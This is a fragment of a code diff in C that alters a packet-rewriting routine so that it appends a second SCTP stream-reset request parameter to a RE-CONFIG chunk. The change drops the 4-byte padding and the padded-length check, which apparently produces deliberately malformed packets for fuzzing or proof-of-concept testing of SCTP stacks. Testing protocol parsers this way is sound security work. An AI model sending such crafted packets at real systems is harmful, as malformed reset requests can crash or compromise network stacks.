@@ -119,7 +119,7 @@ static int append_second_reset(uint8_t *p, size_t *len)
 	uint16_t chunk_len, param_len;
 	uint8_t *param, *second;
 	uint32_t request_seq, response_seq, reset_tsn;
-	size_t padded_len = 20;
+	size_t parameter_size = 18;
 
 	while (chunk_off + 4 <= *len) {
 		chunk_len = get16(p + chunk_off + 2);
@@ -127,14 +127,14 @@ static int append_second_reset(uint8_t *p, size_t *len)
 			return 0;
 		}
 		if (p[chunk_off] == SCTP_CHUNK_RE_CONFIG) {
-			if (injected || chunk_len < 4 + 16 || *len + padded_len > PACKET_SIZE) {
+			if (injected || chunk_len < 4 + 16 || *len + parameter_size > PACKET_SIZE) {
 				fprintf(stderr, "reset chunk shape: injected=%d chunk_len=%u packet_len=%zu\\n", injected, chunk_len, *len);
 				return 0;
 			}
 			param = p + chunk_off + 4;
 			param_len = get16(param + 2);
 			if (get16(param) != SCTP_PARAM_RESET_OUT_REQUEST || param_len < 16 ||
-			    4U + ((param_len + 3U) & ~3U) != chunk_len) {
+			    4U + param_len != chunk_len) {
 				fprintf(stderr, "reset parameter shape: type=%u param_len=%u chunk_len=%u\\n", get16(param), param_len, chunk_len);
 				return 0;
 			}
@@ -142,15 +142,15 @@ static int append_second_reset(uint8_t *p, size_t *len)
 			response_seq = get32(param + 8);
 			reset_tsn = get32(param + 12);
 			second = p + *len;
-			memset(second, 0, padded_len);
+			memset(second, 0, parameter_size);
 			put16(second, SCTP_PARAM_RESET_OUT_REQUEST);
 			put16(second + 2, 18);
 			put32(second + 4, request_seq + 1);
 			put32(second + 8, response_seq);
 			put32(second + 12, reset_tsn);
 			put16(second + 16, 6);
-			*len += padded_len;
-			put16(p + chunk_off + 2, (uint16_t)(chunk_len + padded_len));
+			*len += parameter_size;
+			put16(p + chunk_off + 2, (uint16_t)(chunk_len + parameter_size));
 			update_checksum(p, *len);
 			injected = 1;
 			return 1;
